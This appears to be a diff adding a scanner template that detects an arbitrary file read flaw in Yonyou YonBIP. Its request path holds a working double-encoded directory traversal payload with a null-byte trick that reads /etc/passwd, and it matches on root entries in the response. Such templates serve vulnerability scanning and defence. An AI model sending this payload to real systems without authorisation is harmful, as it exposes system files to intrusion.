@@ -1,0 +1,21 @@
+id: yonyou-yonbip-lfi
+info:
+  name: YonBIP - Arbitrary File Read
+  severity: high
+  tags:
+  - yonyou
+  - yonbip
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/iuap-apcom-workbench/ucf-wh/yonbiplogin/..%252F..%252F..%252F..%252F..%252F..%252F..%252F..%252F..%252F..%252Fetc%252Fpasswd%2500.png.js'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - regex('root:.*:0:0:', body)
+    - contains(content_type, "application/javascript")
+    - status_code == 200
+    condition: and
